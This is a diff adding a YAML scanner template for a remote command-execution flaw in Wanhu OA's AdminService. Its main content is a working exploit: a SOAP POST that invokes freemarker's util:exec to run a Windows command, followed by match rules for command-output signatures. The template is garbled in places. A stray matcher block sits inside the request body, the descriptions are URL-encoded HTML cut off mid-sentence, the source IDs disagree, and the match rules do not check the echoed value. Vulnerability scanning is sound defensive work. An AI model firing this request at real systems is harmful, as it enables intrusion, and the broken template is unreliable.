@@ -1,0 +1,98 @@
+Id:
+VulnIde: 'vuln-Tss-5017'
+Name: '万户OA-命令执行-AdminService'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/defaultroot/services/freemarkerTest;1.js'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/99.0.4844.51 Safari/537.36
+      Accept: */*
+      Content-Type: text/xml;charset=UTF-8
+      SOAPAction: ""
+    PostData: |-
+      <soapenv:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/" xmlns:util="http://utility.template.freemarker" xmlns:soapenc="http://schemas.xmlsoap.org/soap/encoding/">
+      <soapenv:Header/>
+      <soapenv:Body>
+      <util:exec soapenv:encodingStyle="http://schemas.xmlsoap.org/soap/encoding/">
+      <arguments>
+      <string xsi:type="soapenc:string">cmd.exe /c echo 123456</string>
+      </arguments>
+      </util:exec>
+      </soapenv:Body>
+      </soapenv:Envelope>
+      matchers:
+      - type: dsl
+      dsl:
+      - 'status_code_2==200 && contains(body_2,"123456")'%3C/pre%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】万户OA-命令执行-AdminService
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E%3Ccard type="block" name="hr" value="data:{"id":"Lj9cZ"}"%3E%3C/card%3E%3Ch2 data-lake-id="TsGK5" id="TsGK5"%3E%3Cspan data-lake-id="u51a2795f" id="u51a2795f"%3E0x01 产品简介%3C/span%3E%3C/h2%3E%3Cp data-lake-id="u125fca90" id="u125fca90"%3E%3Cspan data-lake-id="u7597695e" id="u7597695e"%3E万户OA ezoffice是万户网络协同办公产品多年来一直将主要精力致力于中高端市场的一款OA协同办公软件产品，统一的基础管理平台，实现用户数据统一管理、权限统一分配、身份统一认证。统一规划门户网站群和协同办公平台，将外网信息维护、客户服务、互动交流和日常工作紧密结合起来，有效提高工作效率。%3C/span%3E%3C/p%3E%3Cp data-lake-id="u62eaaf15" id="u62eaaf15"%3E
+  %3Cimg src="/ueditor/php/upload/image/20240516/1715873466948338.png" title="万户OA-命令执行-AdminService" alt="1711089044240-fc0e25ea-15d9-449b-9b5f-8cbe854fc0fa.png"%3E%3C/img%3E
+  %3Cspan data-lake-id="u6e976754" id="u6e976754"%3E %3C/span%3E%3C/p%3E%3Ch2 data-lake-id="TEkhi" id="TEkhi"%3E%3Cspan data-lake-id="u64b4175b" id="u64b4175b"%3E0x02 漏洞概述%3C/span%3E%3C/h2%3E%3Cp data-lake-id="u45650605" id="u45650605"%3E%3Cspan data-lake-id="u223f9ee6" id="u223f9ee6"%3E万户OA存在一处远程代码执行漏洞，使得攻击者可以通过构造特定的
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-6542）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106542
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 万户OA-命令执行-AdminService
+    Description: |
+      【语料描述】万户OA-命令执行-AdminService
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E%3Ccard type="block" name="hr" value="data:{"id":"Lj9cZ"}"%3E%3C/card%3E%3Ch2 data-lake-id="TsGK5" id="TsGK5"%3E%3Cspan data-lake-id="u51a2795f" id="u51a2795f"%3E0x01 产品简介%3C/span%3E%3C/h2%3E%3Cp data-lake-id="u125fca90" id="u125fca90"%3E%3Cspan data-lake-id="u7597695e" id="u7597695e"%3E万户OA ezoffice是万户网络协同办公产品多年来一直将主要精力致力于中高端市场的一款OA协同办公软件产品，统一的基础管理平台，实现用户数据统一管理、权限统一分配、身份统一认证。统一规划门户网站群和协同办公平台，将外网信息维护、客户服务、互动交流和日常工作紧密结合起来，有效提高工作效率。%3C/span%3E%3C/p%3E%3Cp data-lake-id="u62eaaf15" id="u62eaaf15"%3E
+      %3Cimg src="/ueditor/php/upload/image/20240516/1715873466948338.png" title="万户OA-命令执行-AdminService" alt="1711089044240-fc0e25ea-15d9-449b-9b5f-8cbe854fc0fa.png"%3E%3C/img%3E
+      %3Cspan data-lake-id="u6e976754" id="u6e976754"%3E %3C/span%3E%3C/p%3E%3Ch2 data-lake-id="TEkhi" id="TEkhi"%3E%3Cspan data-lake-id="u64b4175b" id="u64b4175b"%3E0x02 漏洞概述%3C/span%3E%3C/h2%3E%3Cp data-lake-id="u45650605" id="u45650605"%3E%3Cspan data-lake-id="u223f9ee6" id="u223f9ee6"%3E万户OA存在一处远程代码执行漏洞，使得攻击者可以通过构造特定的
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-6542）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-6542)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-6542). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
